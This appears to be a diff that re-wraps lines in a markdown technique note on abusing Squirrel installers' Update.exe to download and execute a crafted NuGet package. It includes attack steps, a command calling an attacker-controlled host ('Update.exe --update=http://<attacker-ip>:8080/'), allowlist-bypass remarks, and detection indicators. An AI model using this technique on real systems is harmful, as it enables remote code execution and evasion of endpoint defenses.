@@ -1,10 +1,14 @@
 # Squirrel/NuGet Update Binary LOLBin Code Execution
 
-Apps built w/ Squirrel installer ship `Update.exe`/`squirrel.exe` accepting `--update=<URL>` → downloads + executes NuGet package from attacker-controlled HTTP server. Legitimate, often code-signed binary → evades endpoint detection. No elevated privileges needed; payload executes as invoking user.
+Apps built w/ Squirrel installer ship `Update.exe`/`squirrel.exe` accepting
+`--update=<URL>` → downloads + executes NuGet package from attacker-controlled
+HTTP server. Legitimate, often code-signed binary → evades endpoint detection.
+No elevated privileges needed; payload executes as invoking user.
 
 ## Indicators
 
-- `Update.exe` or `squirrel.exe` under `%LOCALAPPDATA%\<AppName>\` — Squirrel-managed app
+- `Update.exe` or `squirrel.exe` under `%LOCALAPPDATA%\<AppName>\` —
+  Squirrel-managed app
 - `RELEASES` manifest alongside update binary — definitive confirmation
 - Electron-based or .NET desktop app (high Squirrel adoption)
 - `Update.exe` code-signed by trusted vendor → viable allowlist bypass
@@ -15,7 +19,8 @@ Apps built w/ Squirrel installer ship `Update.exe`/`squirrel.exe` accepting `--u
 
 ### Step 1: Craft Malicious NuGet Package
 
-`.nupkg` = ZIP archive; payload must be at `lib\net45\squirrel.exe` — Squirrel auto-executes this path after extraction.
+`.nupkg` = ZIP archive; payload must be at `lib\net45\squirrel.exe` — Squirrel
+auto-executes this path after extraction.
 
 1. Extract existing `.nupkg`
 2. Navigate to `Exploit-1.5.60-full\lib\net45\`
@@ -55,7 +60,8 @@ Directory:
 Update.exe --update=http://<attacker-ip>:8080/
 ```
 
-Chain: fetch `RELEASES` → download `.nupkg` → extract → execute `lib\net45\squirrel.exe` — all through single `Update.exe` invocation.
+Chain: fetch `RELEASES` → download `.nupkg` → extract → execute
+`lib\net45\squirrel.exe` — all through single `Update.exe` invocation.
 
 ---
 
@@ -83,8 +89,13 @@ Test-Path "$env:LOCALAPPDATA\<AppName>\RELEASES"
 
 ## Key Takeaways
 
-- `Update.exe --update=<URL>` fetches + extracts + executes NuGet package from any attacker HTTP server — no privilege, no package signature check
-- Payload must be at `lib\net45\squirrel.exe` within `.nupkg` ZIP — Squirrel auto-executes that path
-- `RELEASES` file in `%LOCALAPPDATA%\<AppName>\` = definitive Squirrel identification
-- Detect: `Update.exe --update=` args pointing to non-vendor URLs; `Update.exe`/`squirrel.exe` spawning children from `%TEMP%` or extraction dirs
-- Related: Electron LOLBins (`electron.exe --browser-process-path=` for arb JS), NuGet as payload packaging/delivery, LOLBAS catalog
+- `Update.exe --update=<URL>` fetches + extracts + executes NuGet package from
+  any attacker HTTP server — no privilege, no package signature check
+- Payload must be at `lib\net45\squirrel.exe` within `.nupkg` ZIP — Squirrel
+  auto-executes that path
+- `RELEASES` file in `%LOCALAPPDATA%\<AppName>\` = definitive Squirrel
+  identification
+- Detect: `Update.exe --update=` args pointing to non-vendor URLs;
+  `Update.exe`/`squirrel.exe` spawning children from `%TEMP%` or extraction dirs
+- Related: Electron LOLBins (`electron.exe --browser-process-path=` for arb JS),
+  NuGet as payload packaging/delivery, LOLBAS catalog
